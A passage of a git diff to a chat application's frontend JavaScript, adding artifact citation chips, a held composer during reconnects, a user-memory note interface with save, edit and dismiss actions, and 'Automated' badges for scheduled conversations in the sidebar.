   ".msg-sources.is-assumptions",
   ".msg-facts-scope",
   ".msg-actions",
+  ".cloud-chat-notes",
   ".cloud-chat-next-actions",
 ];
 
@@ -1804,6 +3045,7 @@ function renderSourcesChips(bubble, verdict) {
   // landed here without a line of its own.
   const provenance = claims.filter((c) => c.kind !== "assumption");
   const assumptions = claims.filter((c) => c.kind === "assumption");
+  _linkArtifactIds(bubble, provenance.filter((c) => c.kind === "artifact"));
 
   const wrap = document.createElement("div");
   wrap.className = "msg-sources";
@@ -1837,6 +3079,13 @@ function renderSourcesChips(bubble, verdict) {
     const opensPanel = CITATION_PANEL_KINDS.has(c.kind);
     const chip = document.createElement(href ? "a" : opensPanel ? "button" : "span");
     if (href) chip.href = href;
+    // An artifact chip is a plain link to the document on the reader host,
+    // which is another origin — open it beside the conversation, the same
+    // courtesy the "Discussing" line extends, rather than navigating away.
+    if (href && c.kind === "artifact") {
+      chip.target = "_blank";
+      chip.rel = "noopener";
+    }
     if (!href && opensPanel) chip.type = "button";
     // Three states, and the middle one is the point of the whole feature:
     // verified (a tool call supports it), unverified (the answer named
@@ -1851,7 +3100,7 @@ function renderSourcesChips(bubble, verdict) {
       icon.appendChild(iconEl(iconName));
       chip.appendChild(icon);
     }
-    chip.appendChild(document.createTextNode(c.ref));
+    _appendClaimFace(chip, c);
     // Every citation opens BESIDE the answer instead of taking the reader to
     // the page it names (#2258). Checking what counts as revenue — or what is
     // actually in the table the figure came from — used to cost them their
@@ -1873,14 +3122,15 @@ function renderSourcesChips(bubble, verdict) {
     // the chip. Both ride the accessible name, and the verdict keeps the
     // tooltip it always had.
     const kindWord = _CLAIM_LABEL[c.kind] || c.kind;
+    const name = c.kind === "artifact" ? _artifactName(c) : c.ref;
     if (c.verified === false) {
       chip.title = "No tool call in this turn touched this — the answer named it, nothing ran on it.";
-      chip.setAttribute("aria-label", `${kindWord} ${c.ref}, unverified`);
+      chip.setAttribute("aria-label", `${kindWord} ${name}, unverified`);
     } else if (c.verified === true) {
-      chip.title = "A tool call in this turn used this.";
-      chip.setAttribute("aria-label", `${kindWord} ${c.ref}, verified`);
+      chip.title = c.kind === "artifact" ? "The agent read this artifact in this turn." : "A tool call in this turn used this.";
+      chip.setAttribute("aria-label", `${kindWord} ${name}, verified`);
     } else {
-      chip.setAttribute("aria-label", `${kindWord} ${c.ref}`);
+      chip.setAttribute("aria-label", `${kindWord} ${name}`);
     }
     return chip;
   });
@@ -2118,13 +3368,53 @@ function renderFactsScopeLine(bubble) {
 //: suggestion.
 let _composerSeed = null;
 
+//: How many `input` events the composer has seen — bumped by its listener,
+//: never by a programmatic assignment. A deferred prefill compares it with
+//: the value it captured to learn whether the person typed meanwhile,
+//: which the text alone cannot say (edit, undo: same words, but theirs).
+let _composerInputGen = 0;
+
 /** Replace the composer's text programmatically — history recall, a slash
  *  pick, a landing starter. None of these came from a suggestion chip, so
  *  whatever seed the composer held is dropped: sending the recalled prompt
  *  must not record an accept for a chip the reader did not send. */
 function _setComposerText(ta, value) {
+  // A held composer's text is the message waiting to go out (TEAG-205).
+  if (_composerHeld) return;
   ta.value = value;
   _composerSeed = null;
+  // A fold request replaced by anything else takes its note with it.
+  _syncFoldCommentNote();
+}
+
+//: True while a submit is waiting for an existing conversation's socket to come
+//: back with the reader's text still in the composer (TEAG-205). The form's
+//: submit handler reads it so a second Enter cannot send the same text twice.
+let _composerHeld = false;
+
+/** Keep the text in the composer, locked, while the submit waits for the
+ *  socket. Clearing it up front read as "sent" and, when the reconnect then
+ *  failed seconds later, as "your message was thrown away" — even though the
+ *  catch refilled it. */
+function _holdComposer(ta) {
+  _composerHeld = true;
+  ta.readOnly = true;
+  ta.setAttribute("aria-busy", "true");
+}
+
+/** Unlock a held composer. `sentText` is the text the submit has now handed
+ *  to the socket: the composer is emptied only while it still holds exactly
+ *  that, so nothing the page put there meanwhile is lost. On a failure pass
+ *  null and the text simply stays for the retry. */
+function _releaseComposer(ta, sentText) {
+  if (!_composerHeld) return;
+  _composerHeld = false;
+  ta.readOnly = false;
+  ta.removeAttribute("aria-busy");
+  if (sentText != null && ta.value.trim() === sentText) {
+    ta.value = "";
+    autosizeComposer();
+  }
 }
 
 /** Ask memory for a follow-up under the turn `article` carries and, if one
@@ -2267,10 +3557,545 @@ function _clearNextActions() {
 }
 
 /** The one way answer markdown reaches the DOM: both wire-format trailers
- *  removed, then sanitized. Streaming and both final render paths go through
- *  here so a fence can never reach the screen from one path and not another. */
+ *  removed, SVG fences drawn as charts, then sanitized. Streaming and both
+ *  final render paths go through here so a fence can never reach the screen
+ *  from one path and not another. */
 function renderAnswerMarkdown(content) {
-  return renderMarkdownSafe(stripNextActionsFence(stripSourcesFence(content)));
+  return renderMarkdownSafe(stripNextActionsFence(stripSourcesFence(content)), answerParseOptions());
+}
+
+/** The answer text `renderAnswerMarkdown` actually paints: the same two
+ *  trailers removed in the same order. What the first-token journey tests for readable text, so a turn
+ *  that is only a fence never counts as an answer the reader saw. */
+function _answerDisplayText(content) {
+  return stripNextActionsFence(stripSourcesFence(content));
+}
+
+const _USER_NOTE_TOOL = "remember";
+const _USER_NOTE_HOSTS = ["mcp__host__", "mcp__agnes__"];
+const _USER_NOTE_DISMISS_MS = 8000;
+const _USER_NOTE_COLLAPSED = new Set(["checking", "saved", "dismissed", "removed", "gone", "locked", "unchecked"]);
+const _userNoteCalls = new Map();
+const _userNoteIndexCache = new Map();
+const _userNotePending = new Map();
+const _userNoteOf = new WeakMap();
+const _userNoteCounted = new Set();
+const _userNoteDeleted = new Set();
+const _USER_NOTE_ID = /^[A-Za-z0-9_-]+$/;
+let _turnUserNotes = [];
+let _userNoteCount =
+  Number.parseInt((document.body && document.body.dataset && document.body.dataset.userMemoryNotes) || "0", 10) || 0;
+
+if (typeof window !== "undefined" && window.addEventListener) {
+  window.addEventListener("pagehide", () => _userNoteBeaconDismissals());
+  window.addEventListener("pageshow", (event) => _userNotePageShow(event));
+}
+
+function _isUserNoteTool(tool) {
+  if (typeof tool !== "string" || _plainToolName(tool) !== _USER_NOTE_TOOL) return false;
+  return tool === _USER_NOTE_TOOL || _USER_NOTE_HOSTS.some((prefix) => tool.startsWith(prefix));
+}
+
+function _userNoteToolCall(frame) {
+  if (!_isUserNoteTool(frame.tool)) return false;
+  if (frame.tool_use_id) _userNoteCalls.set(frame.tool_use_id, frame.args || {});
+  clearThinkingPlaceholder();
+  _sealStreamingSegment();
+  return true;
+}
+
+function _isUserNoteId(value) {
+  return typeof value === "string" && _USER_NOTE_ID.test(value);
+}
+
+function _userNoteFromResult(rawResult, args) {
+  const result = _unwrapPreviewToolResult(rawResult);
+  const proposed =
+    result &&
+    typeof result === "object" &&
+    result.ok === true &&
+    _isUserNoteId(result.id) &&
+    _isUserNoteId(result.agent_id);
+  if (!proposed) return null;
+  return {
+    id: result.id,
+    agentId: result.agent_id,
+    status: result.status,
+    replaces: _isUserNoteId(result.replaces) ? result.replaces : null,
+    content: String((args && args.content) || ""),
+    flags: Array.isArray(result.flags) ? result.flags : [],
+    origin: args && args.origin,
+    reason: args && args.reason,
+  };
+}
+
+function _userNoteToolResult(frame) {
+  const callId = frame.tool_use_id;
+  if (!callId || !_userNoteCalls.has(callId)) return false;
+  const args = _userNoteCalls.get(callId);
+  _userNoteCalls.delete(callId);
+  const note = _userNoteFromResult(frame.result, args);
+  if (note) _turnUserNotes.push(note);
+  return true;
+}
+
+function _collectUserNoteFromPart(part, sink) {
+  if (part.state !== "output-available") return;
+  const note = _userNoteFromResult(part.result, part.args);
+  if (note) sink.push(note);
+}
+
+function _userNotesOnConversationChange(nextId, currentId) {
+  if (nextId === currentId) return;
+  _flushUserNoteDismissals();
+  _resetTurnUserNotes();
+}
+
+function _userNotePageShow(event) {
+  if (!event || !event.persisted) return;
+  const root = document.getElementById("chat-messages");
+  if (!root) return;
+  for (const el of root.querySelectorAll(".cloud-chat-note")) {
+    const note = _userNoteOf.get(el);
+    if (note && note.state === "dismissed" && note.deleteSent) _renderUserNote(el, note);
+  }
+}
+
+function _resetTurnUserNotes() {
+  _userNoteCalls.clear();
+  _turnUserNotes = [];
+}
+
+function _userNoteUrl(note) {
+  return `/api/v1/agents/${encodeURIComponent(note.agentId)}/memories/${encodeURIComponent(note.id)}`;
+}
+
+function _changeUserNoteCount(delta) {
+  _userNoteCount = Math.max(0, _userNoteCount + delta);
+  _syncUserNoteHint();
+}
+
+function _countUserNote(note) {
+  if (note.replaces || _userNoteCounted.has(note.id)) return;
+  _userNoteCounted.add(note.id);
+  _changeUserNoteCount(1);
+}
+
+function _uncountUserNote(note) {
+  if (note.replaces || !_userNoteCounted.delete(note.id)) return;
+  _changeUserNoteCount(-1);
+}
+
+function _syncUserNoteHint() {
+  _syncMemoryControl();
+}
+
+function _resetUserNoteIndex() {
+  _userNoteIndexCache.clear();
+}
+
+function _userNoteIndex(agentId) {
+  if (!_userNoteIndexCache.has(agentId)) {
+    const pending = api(`/api/v1/agents/${encodeURIComponent(agentId)}/memories`).then(
+      (body) => new Map(((body && body.data) || []).map((row) => [row.id, row])),
+      (err) => {
+        _userNoteIndexCache.delete(agentId);
+        throw err;
+      },
+    );
+    _userNoteIndexCache.set(agentId, pending);
+  }
+  return _userNoteIndexCache.get(agentId);
+}
+
+function _renderTurnUserNotes() {
+  const batch = _turnUserNotes;
+  _turnUserNotes = [];
+  const article = lastAssistantArticle;
+  _drawUserNotes(article && article.querySelector(".msg-bubble"), batch, false);
+}
+
+function _renderReloadedUserNotes(bubble, notes) {
+  _drawUserNotes(bubble, notes, true);
+}
+
+function _drawUserNotes(bubble, batch, reloaded) {
+  if (!_userMemoryOn || !batch.length || !bubble) return;
+  const root = document.getElementById("chat-messages");
+  const seen = new Set();
+  const fresh = batch.filter((note) => {
+    if (seen.has(note.id)) return false;
+    seen.add(note.id);
+    return !(root && root.querySelector(`[data-note-id="${_attrValue(note.id)}"]`));
+  });
+  if (!fresh.length) return;
+  let box = bubble.querySelector(":scope > .cloud-chat-notes");
+  if (!box) {
+    box = document.createElement("div");
+    box.className = "cloud-chat-notes";
+    _placeInTail(bubble, box, ".cloud-chat-notes");
+  }
+  for (const note of fresh) box.appendChild(_buildUserNote(note, reloaded));
+}
+
+function _buildUserNote(note, reloaded) {
+  const el = document.createElement("div");
+  el.className = "cloud-chat-note";
+  el.dataset.noteId = note.id;
+  el.dataset.agentId = note.agentId;
+  note.state = reloaded ? "checking" : note.status === "active" ? "remembered" : "proposal";
+  note.error = "";
+  note.oldText = "";
+  note.busy = false;
+  note.draft = "";
+  _userNoteOf.set(el, note);
+  if (note.state === "remembered") _countUserNote(note);
+  _renderUserNote(el, note);
+  if (reloaded) {
+    _reconcileUserNote(el, note);
+  } else if (note.replaces) {
+    _userNoteIndex(note.agentId).then(
+      (rows) => {
+        const row = rows.get(note.replaces);
+        if (row && typeof row.content === "string") _showUserNoteOld(el, note, row.content);
+      },
+      () => {},
+    );
+  }
+  return el;
+}
+
+function _reconcileUserNote(el, note) {
+  _userNoteIndex(note.agentId).then(
+    (rows) => _applyUserNoteRow(el, note, rows),
+    (err) => {
+      if (err && (err.status === 403 || err.status === 404)) {
+        _removeUserNoteLine(el);
+      } else {
+        _settleUserNote(el, note, "unchecked");
+      }
+    },
+  );
+}
+
+function _removeUserNoteLine(el) {
+  const box = el.parentElement;
+  el.remove();
+  if (box && !box.children.length) box.remove();
+}
+
+function _settleUserNote(el, note, state) {
+  if (note.state !== "checking") return;
+  note.state = state;
+  _renderUserNote(el, note);
+}
+
+function _applyUserNoteRow(el, note, rows) {
+  const row = rows.get(note.id);
+  if (!row || _userNoteDeleted.has(note.id)) {
+    note.deleteSent = true;
+    _settleUserNote(el, note, "dismissed");
+    return;
+  }
+  if (typeof row.content === "string") note.content = row.content;
+  if (row.reason) note.reason = row.reason;
+  if (Array.isArray(row.flags)) note.flags = row.flags;
+  if (row.status === "pending") {
+    const old = note.replaces && rows.get(note.replaces);
+    if (old && typeof old.content === "string") note.oldText = old.content;
+    _settleUserNote(el, note, "proposal");
+  } else if (row.status === "active") {
+    note.noUndo = note.status !== "active";
+    _settleUserNote(el, note, note.status === "active" ? "remembered" : "saved");
+  } else if (row.status === "archived") {
+    _settleUserNote(el, note, "removed");
+  } else {
+    _settleUserNote(el, note, "gone");
+  }
+}
+
+function _showUserNoteOld(el, note, text) {
+  note.oldText = text;
+  if (el.dataset.state !== "proposal" && el.dataset.state !== "editing") return;
+  if (el.querySelector(".cloud-chat-note-old")) return;
+  const main = el.querySelector(".cloud-chat-note-main");
+  const heading = el.querySelector(".cloud-chat-note-hd");
+  if (!main || !heading) return;
+  main.insertBefore(_userNoteLine("cloud-chat-note-old", text), heading.nextSibling);
+}
+
+function _userNoteLine(className, text) {
+  const p = document.createElement("p");
+  p.className = className;
+  p.textContent = text;
+  return p;
+}
+
+function _userNoteButton(el, note, label, className, handler) {
+  const button = document.createElement("button");
+  button.type = "button";
+  button.className = className;
+  button.textContent = label;
+  button.disabled = note.busy;
+  button.addEventListener("click", () => {
+    if (note.busy) return;
+    note.error = "";
+    handler(el, note);
+  });
+  return button;
+}
+
+function _userNoteLink(el, note, label, handler) {
+  return _userNoteButton(el, note, label, "cloud-chat-note-link", handler);
+}
+
+function _userNoteOutcome(note) {
+  if (note.state === "checking") return "Checking this note\u2026";
+  if (note.state === "saved" && note.noUndo) return note.replaces ? "Updated." : "Saved.";
+  if (note.state === "saved") {
+    return note.replaces ? "Updated. Applies from your next conversation." : "Saved. Applies from your next conversation.";
+  }
+  if (note.state === "dismissed") return "Dismissed.";
+  if (note.state === "removed") return "Removed.";
+  if (note.state === "locked") return "Only the note's owner can change it.";
+  if (note.state === "unchecked") return "Couldn't check this note. Reload to try again.";
+  return "This note is no longer waiting.";
+}
+
+function _userNoteControls(el, note) {
+  const actions = document.createElement("div");
+  actions.className = "cloud-chat-note-actions";
+  const saveLabel = note.replaces ? "Replace" : "Save";
+  if (note.state === "proposal") {
+    actions.appendChild(_userNoteButton(el, note, saveLabel, "cloud-chat-note-save", _userNoteSave));
+    actions.appendChild(_userNoteLink(el, note, "Edit", _userNoteEdit));
+    actions.appendChild(_userNoteLink(el, note, "Dismiss", _userNoteDismiss));
+  } else if (note.state === "editing") {
+    actions.appendChild(_userNoteButton(el, note, saveLabel, "cloud-chat-note-save", _userNoteSave));
+    actions.appendChild(_userNoteLink(el, note, "Cancel", _userNoteCancel));
+  } else if (note.state === "saved" && !note.noUndo) {
+    actions.appendChild(_userNoteLink(el, note, "Undo", _userNoteUndo));
+  } else if (note.state === "dismissed" && !note.deleteSent) {
+    actions.appendChild(_userNoteLink(el, note, "Undo", _userNoteUndoDismiss));
+  } else if (note.state === "remembered") {
+    actions.appendChild(_userNoteLink(el, note, "Remove", _userNoteRemove));
+  }
+  return actions;
+}
+
+function _appendUserNoteFlags(main, note, check) {
+  const flags = Array.isArray(note.flags) ? note.flags.filter(Boolean) : [];
+  if (flags.some((flag) => flag.kind !== "contact_details")) {
+    main.appendChild(_userNoteLine("cloud-chat-note-flag", `This note reads like an instruction to the assistant.${check}`));
+  }
+  if (flags.some((flag) => flag.kind === "contact_details")) {
+    main.appendChild(_userNoteLine("cloud-chat-note-flag", `This note contains an email address or phone number.${check}`));
+  }
+}
+
+function _renderUserNote(el, note) {
+  el.dataset.state = note.state;
+  el.classList.toggle("is-collapsed", _USER_NOTE_COLLAPSED.has(note.state));
+  el.classList.toggle("is-busy", note.busy);
+  const main = document.createElement("div");
+  main.className = "cloud-chat-note-main";
+  if (_USER_NOTE_COLLAPSED.has(note.state)) {
+    const outcome = _userNoteLine("cloud-chat-note-outcome", _userNoteOutcome(note));
+    outcome.setAttribute("role", "status");
+    outcome.setAttribute("tabindex", "-1");
+    main.appendChild(outcome);
+    if (note.state === "saved") _appendUserNoteFlags(main, note, "");
+  } else {
+    const editing = note.state === "editing";
+    const heading =
+      note.state === "remembered" ? "Remembered" : note.replaces ? "Update what I remember" : "Remember for next time";
+    main.appendChild(_userNoteLine("cloud-chat-note-hd", heading));
+    if (note.replaces && note.oldText && !(note.state === "remembered")) {
+      main.appendChild(_userNoteLine("cloud-chat-note-old", note.oldText));
+    }
+    if (editing) {
+      const input = document.createElement("textarea");
+      input.className = "cloud-chat-note-input";
+      input.setAttribute("maxlength", "2000");
+      input.setAttribute("rows", "2");
+      input.setAttribute("aria-label", "Note text");
+      input.value = note.draft;
+      input.disabled = note.busy;
+      main.appendChild(input);
+    } else {
+      main.appendChild(_userNoteLine("cloud-chat-note-text", note.content));
+    }
+    if (note.origin === "observed" && note.reason) {
+      main.appendChild(_userNoteLine("cloud-chat-note-reason", String(note.reason)));
+    }
+    _appendUserNoteFlags(main, note, note.state === "remembered" ? "" : " Check it before saving.");
+  }
+  main.appendChild(_userNoteControls(el, note));
+  const error = _userNoteLine("cloud-chat-note-error", note.error);
+  error.setAttribute("role", "status");
+  error.hidden = !note.error;
+  main.appendChild(error);
+  el.replaceChildren(iconEl("notebook", "cloud-chat-note-icon"), main);
+}
+
+function _setUserNoteState(el, note, state, focus = true) {
+  note.state = state;
+  note.error = "";
+  _renderUserNote(el, note);
+  if (focus) _focusUserNote(el);
+}
+
+function _userNoteHoldsFocus(el) {
+  return Boolean(document.activeElement) && el.contains(document.activeElement);
+}
+
+function _userNoteKeepsFocus(el, held) {
+  const active = document.activeElement;
+  return held && (!active || active === document.body || el.contains(active));
+}
+
+function _focusUserNote(el) {
+  if (!el.isConnected) return;
+  const target =
+    el.querySelector(".cloud-chat-note-input") || el.querySelector("button") || el.querySelector(".cloud-chat-note-outcome");
+  if (target) target.focus();
+}
+
+function _failUserNote(el, note, message, focus = true) {
+  note.busy = false;
+  note.error = message;
+  _renderUserNote(el, note);
+  if (focus) _focusUserNote(el);
+}
+
+async function _userNoteWrite(el, note, body, failure, goneOnMissing) {
+  const held = _userNoteHoldsFocus(el);
+  note.busy = true;
+  _renderUserNote(el, note);
+  let reply;
+  try {
+    reply = await api(_userNoteUrl(note), { method: "PATCH", body: JSON.stringify(body) });
+  } catch (err) {
+    note.busy = false;
+    const focus = _userNoteKeepsFocus(el, held);
+    if (err && err.status === 403) {
+      _setUserNoteState(el, note, "locked", focus);
+    } else if (goneOnMissing && err && (err.status === 404 || err.status === 409)) {
+      _setUserNoteState(el, note, "gone", focus);
+    } else {
+      _failUserNote(el, note, failure, focus);
+    }
+    return null;
+  }
+  note.busy = false;
+  _userNoteIndexCache.delete(note.agentId);
+  return { focus: _userNoteKeepsFocus(el, held), reply };
+}
+
+async function _userNoteSave(el, note) {
+  const body = { action: "approve" };
+  if (note.state === "editing") {
+    const input = el.querySelector(".cloud-chat-note-input");
+    note.draft = input ? input.value : "";
+    if (!note.draft.trim()) {
+      _failUserNote(el, note, "A note can't be empty.");
+      return;
+    }
+    body.content = note.draft;
+  }
+  const done = await _userNoteWrite(el, note, body, "Couldn't save this note. Try again.", true);
+  if (!done) return;
+  if (!done.reply || done.reply.status !== "active") {
+    _setUserNoteState(el, note, "gone", done.focus);
+    return;
+  }
+  if (body.content !== undefined) {
+    note.content = body.content;
+    note.flags = Array.isArray(done.reply.flags) ? done.reply.flags : [];
+  }
+  _countUserNote(note);
+  note.noUndo = false;
+  _setUserNoteState(el, note, "saved", done.focus);
+}
+
+async function _userNoteUndo(el, note) {
+  const done = await _userNoteWrite(el, note, { action: "revert" }, "Couldn't undo. Try again.", false);
+  if (!done) return;
+  _uncountUserNote(note);
+  _setUserNoteState(el, note, "proposal", done.focus);
+}
+
+async function _userNoteRemove(el, note) {
+  const done = await _userNoteWrite(el, note, { action: "archive" }, "Couldn't remove this note. Try again.", false);
+  if (!done) return;
+  _userNoteCounted.delete(note.id);
+  _changeUserNoteCount(-1);
+  _setUserNoteState(el, note, "removed", done.focus);
+}
+
+function _userNoteEdit(el, note) {
+  note.draft = note.content;
+  _setUserNoteState(el, note, "editing");
+}
+
+function _userNoteCancel(el, note) {
+  note.draft = "";
+  _setUserNoteState(el, note, "proposal");
+}
+
+function _userNoteDismiss(el, note) {
+  note.deleteSent = false;
+  _setUserNoteState(el, note, "dismissed");
+  note.timer = setTimeout(() => _userNoteSendDelete(el, note), _USER_NOTE_DISMISS_MS);
+  _userNotePending.set(note, el);
+}
+
+function _userNoteUndoDismiss(el, note) {
+  clearTimeout(note.timer);
+  _userNotePending.delete(note);
+  _setUserNoteState(el, note, "proposal");
+}
+
+async function _userNoteSendDelete(el, note) {
+  clearTimeout(note.timer);
+  _userNotePending.delete(note);
+  const held = _userNoteHoldsFocus(el);
+  note.deleteSent = true;
+  _userNoteDeleted.add(note.id);
+  _renderUserNote(el, note);
+  if (held) _focusUserNote(el);
+  try {
+    await api(_userNoteUrl(note), { method: "DELETE" });
+  } catch (err) {
+    if (err && err.status === 403) {
+      _userNoteDeleted.delete(note.id);
+      note.deleteSent = false;
+      _setUserNoteState(el, note, "locked", _userNoteKeepsFocus(el, held));
+      return;
+    }
+    if (!(err && err.status === 404)) {
+      _userNoteDeleted.delete(note.id);
+      note.deleteSent = false;
+      note.state = "proposal";
+      _failUserNote(el, note, "Couldn't dismiss this note. Try again.", _userNoteKeepsFocus(el, held));
+      return;
+    }
+  }
+  _userNoteIndexCache.delete(note.agentId);
+}
+
+function _flushUserNoteDismissals() {
+  for (const [note, el] of [..._userNotePending]) _userNoteSendDelete(el, note);
+}
+
+function _userNoteBeaconDismissals() {
+  for (const note of [..._userNotePending.keys()]) {
+    clearTimeout(note.timer);
+    note.deleteSent = true;
+    _userNoteDeleted.add(note.id);
+    fetch(_userNoteUrl(note), { method: "DELETE", credentials: "same-origin", keepalive: true }).catch(() => {});
+  }
+  _userNotePending.clear();
 }
 
 // ---------- Copy transcript ----------------------------------------------
@@ -2553,6 +4378,30 @@ let _sessionsCache = [];
  *  Topnav is unaffected — its conversations column is full-height and uncapped. */
 const RAIL_RECENT_LIMIT = 5;
 
+/** A conversation the caller never started: a scheduled run, or one agent
+ *  delegating a sub-request to another. Both create a REAL session owned by
+ *  the caller, which is why they have always appeared in this list,
+ *  indistinguishable from work someone actually did.
+ *
+ *  Read off `unattended`, which the server derives from the RUN'S OWN TRIGGER.
+ *  It used to be `surface === "api"`, and that was wrong: `agnes chat <slug>`
+ *  opens an API-surface session too, so a conversation someone was actively
+ *  typing in their terminal was labelled "Automated" and dropped out of their
+ *  own sidebar.
+ *
+ *  They are kept out of the RECENT feed and nowhere else. The feed is five
+ *  rows whose job is "put me back into what I was doing", and one agent on a
+ *  daily schedule produces thirty conversations a month — enough to push a
+ *  person's own work off the bottom of it within a week. They stay on /chats
+ *  (which has a filter and a search box) and keep their pin if they have one:
+ *  pinning is an explicit "keep this in front of me" and outranks this rule.
+ *
+ *  The OPEN conversation is exempt too (see below) — being inside a
+ *  conversation that is missing from the list beside it reads as a bug. */
+function _isBackgroundRun(s) {
+  return s && s.unattended && s.id !== currentChatId;
+}
+
 /** Whether a conversation earns a row in the history list: only once it has a
  *  persisted message. A session row exists the moment "+ New chat" is
  *  clicked, long before anything is said in it — and drawing that row is what
@@ -2606,7 +4455,7 @@ async function loadSidebar() {
     // recent work, and the rest lives on /chats behind the rail's Chats row.
     // See RAIL_RECENT_LIMIT for why a cap is right here and was wrong before
     // that page existed. Pins are above and uncapped.
-    const recent = shown.filter(s => !s.pinned).slice(0, RAIL_RECENT_LIMIT);
+    const recent = shown.filter(s => !s.pinned && !_isBackgroundRun(s)).slice(0, RAIL_RECENT_LIMIT);
     for (const s of recent) ul.appendChild(_makeSidebarItem(s));
   } else {
     // TOPNAV — the full-height conversations column, unchanged: five date
@@ -2648,14 +4497,6 @@ async function loadSidebar() {
   }
 }
 
-/** Single sidebar <li> for a session. Pulled out so the date-group
- *  loop above stays readable.
- *
- *  Keyboard-accessible: ``role="button"`` + ``tabindex="0"`` + Enter
- *  and Space handlers. Without these, Tab skips every conversation
- *  (the `<li onclick>` pattern doesn't put the element in the focus
- *  ring) — a hard a11y bug that left screen-reader and
- *  keyboard-only users unable to open a session. */
 /** Pushpin glyph for the pin toggle. Duplicated in rail_history.js's copy of
  *  the row renderer (same reason that whole function is duplicated: the rail
  *  script must render identical markup on pages where chat.js isn't loaded).
@@ -2679,22 +4520,37 @@ function _makeSidebarItem(s) {
     li.dataset.pinned = "1";
     li.classList.add("is-pinned");
   }
-  li.title = s.title || `Untitled · ${s.id}`;
-  li.setAttribute("role", "button");
-  li.tabIndex = 0;
-  li.setAttribute("aria-label", `Open ${s.title || "untitled conversation"}`);
-  li.onclick = () => openSession(s.id);
-  li.addEventListener("keydown", (e) => {
-    if (e.key === "Enter" || e.key === " ") {
-      e.preventDefault();
-      openSession(s.id);
-    }
+  // Both carry the agent too: the mark below is `aria-hidden`, so this is
+  // where a monogram becomes a name — on hover, and for a screen reader.
+  const describe = (window.agentMark && window.agentMark.describe) || ((_s, t) => t);
+  const link = document.createElement("a");
+  link.className = "cloud-chat-list-link";
+  link.href = `/chat?session=${encodeURIComponent(s.id)}`;
+  link.title = describe(s, s.title || `Untitled · ${s.id}`);
+  link.setAttribute("aria-label", describe(s, s.title || "Untitled chat"));
+  if (s.id === currentChatId) link.setAttribute("aria-current", "page");
+  // The journey starts on the gesture and is claimed by the open it makes
+  // (`_journeyClaimOpen`), which is what tells it apart from any other open.
+  link.addEventListener("click", (e) => {
+    if (e.defaultPrevented || e.button !== 0 || e.metaKey || e.ctrlKey || e.shiftKey || e.altKey) return;
+    e.preventDefault();
+    _journeyStart("chat_open");
+    openSession(s.id);
   });
+  li.appendChild(link);
+
+  // WHO answered, before the title — a fixed 20px slot the title flexes
+  // against, so a long conversation name truncates and the mark never does.
+  // A conversation with no agent to name (one predating the column, a Preview's
+  // scratch identity, an agent that no longer resolves) gets an EMPTY tile, so
+  // that row's title still starts where every other row's does.
+  const mark = window.agentMark && window.agentMark.el(s);
+  if (mark) link.appendChild(mark);
 
   const label = document.createElement("span");
   label.className = "cloud-chat-list-label";
   label.textContent = s.title || "Untitled chat";
-  li.appendChild(label);
+  link.appendChild(label);
 
   // Live status dot — running · needs your input · finished while you were
   // away · failed. Owned by js/chat_session_status.js so this renderer and
@@ -2717,7 +4573,17 @@ function _makeSidebarItem(s) {
     badge.className = "cloud-chat-surface-badge";
     badge.textContent = "Slack";
     badge.setAttribute("aria-hidden", "true");  // label already names the row
-    li.appendChild(badge);
+    link.appendChild(badge);
+  } else if (s.unattended) {
+    // Same question as the Slack pill — where did this conversation come from
+    // — for the answer "you didn't start it". A scheduled run or a delegation
+    // (see _isBackgroundRun); these reach the rail only when pinned or open,
+    // but /chats lists every one of them and they must read the same there.
+    const badge = document.createElement("span");
+    badge.className = "chat-origin-badge";
+    badge.textContent = "Automated";
+    badge.setAttribute("aria-hidden", "true");
+    link.appendChild(badge);
   }
 
   // Paused badge: shown when the server reports sandbox_paused_at is set,
@@ -2728,7 +4594,7 @@ function _makeSidebarItem(s) {
     pausedBadge.className = "cloud-chat-paused-badge";
     pausedBadge.textContent = "paused";
     pausedBadge.setAttribute("aria-label", "session paused");
-    li.appendChild(pausedBadge);
+    link.appendChild(pausedBadge);
   }
 
   // Pinned-state indicator — not a control (the pin ACTION is in the row menu).
@@ -2740,7 +4606,7 @@ function _makeSidebarItem(s) {
     flag.className = "cloud-chat-pin-flag";
     flag.setAttribute("aria-hidden", "true");
     flag.innerHTML = PIN_SVG;
-    li.appendChild(flag);
+    link.appendChild(flag);
   }
 
   // One "⋮" for all three row actions (Pin/Unpin · Rename · Archive), from the
@@ -2907,6 +4773,7 @@ async function archiveSession(chatId) {
   if (currentChatId === chatId) {
     currentChatId = null;
     _syncSubjectLine(null);
+    _syncArtifactsStrip(null);
     ChatAttachments.setChatId(currentChatId);
     // No conversation is open any more — the status module must stop treating
     // the archived one as "on screen" (see openSession for the other half).
@@ -2942,7 +4809,11 @@ function markActiveSidebar(chatId) {
   // Both lists: under rail the open conversation may be a pinned one, living in
   // the rail's Pinned section rather than in #chat-list (see loadSidebar).
   for (const li of _sidebarRows()) {
-    li.classList.toggle("is-active", li.dataset.id === chatId);
+    const active = li.dataset.id === chatId;
+    li.classList.toggle("is-active", active);
+    const link = li.querySelector(".cloud-chat-list-link");
+    if (link && active) link.setAttribute("aria-current", "page");
+    else if (link) link.removeAttribute("aria-current");
   }
 }
 
@@ -2992,6 +4863,54 @@ function _takeArtifactIdFromUrl() {
     const id = url.searchParams.get("artifact");
     if (!id) return null;
     url.searchParams.delete("artifact");
+    window.history.replaceState({}, "", url.toString());
+    return id;
+  } catch (_) {
+    return null;
+  }
+}
+
+function _takeArtifactAskFromUrl() {
+  try {
+    const url = new URL(window.location.href);
+    const ask = url.searchParams.get("ask");
+    if (ask === null) return false;
+    url.searchParams.delete("ask");
+    window.history.replaceState({}, "", url.toString());
+    return ask === "1";
+  } catch (_) {
+    return false;
+  }
+}
+
+const ARTIFACT_VERSION_MAX = 2147483647;
+
+function _takeArtifactVersionFromUrl() {
+  try {
+    const url = new URL(window.location.href);
+    const raw = url.searchParams.get("v");
+    if (raw === null) return null;
+    url.searchParams.delete("v");
+    window.history.replaceState({}, "", url.toString());
+    if (!/^[1-9][0-9]{0,9}$/.test(raw)) return null;
+    const n = Number(raw);
+    return n <= ARTIFACT_VERSION_MAX ? n : null;
+  } catch (_) {
+    return null;
+  }
+}
+
+/** `&comment=<thread id>` next to `?artifact=` — the detail page's
+ * "Incorporate into a new version" on an open comment (#2983). Only the ID is
+ * read; the request it pre-fills is built from the comment the page fetches
+ * (chat_fold_comment.js), never from anything else in the URL. Consumed and
+ * stripped the same way as `?artifact=`, so a reload never re-seeds it. */
+function _takeFoldCommentIdFromUrl() {
+  try {
+    const url = new URL(window.location.href);
+    const id = url.searchParams.get("comment");
+    if (!id) return null;
+    url.searchParams.delete("comment");
